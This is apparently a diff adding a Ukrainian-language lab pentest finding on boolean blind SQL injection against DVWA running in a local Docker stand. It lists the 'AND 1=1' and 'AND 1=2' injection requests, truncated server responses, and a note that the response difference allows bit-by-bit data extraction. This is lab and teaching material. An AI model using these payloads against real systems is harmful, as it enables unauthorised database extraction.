@@ -1,0 +1,18 @@
+# В2. Сліпа SQL-ін'єкція (CWE-89, OWASP A03:2021) — /vulnerabilities/sqli_blind
+# Ціль: http://127.0.0.1:8080 (стенд Docker Compose, сервіс dvwa, Apache/www-data). Дані синтетичні.
+
+=== ЗАПИТ ===
+GET /vulnerabilities/sqli_blind/?id=1' AND 1=1 -- -&Submit=Submit
+GET /vulnerabilities/sqli_blind/?id=1' AND 1=2 -- -&Submit=Submit
+
+=== ВІДПОВІДЬ СЕРВЕРА (код 200), фрагмент ===
+Умова 1=1:
+User ID:
+				<input type="text" size="15" name="id">
+				<input typ
+
+Умова 1=2:
+User ID is MISSING from the database.
+
+=== ОЗНАКА ЕКСПЛУАТАЦІЇ ===
+Істинна умова дає 'exists'=True, хибна 'exists'=False. Різниця відповідей — булевий канал для побітового вилучення даних.
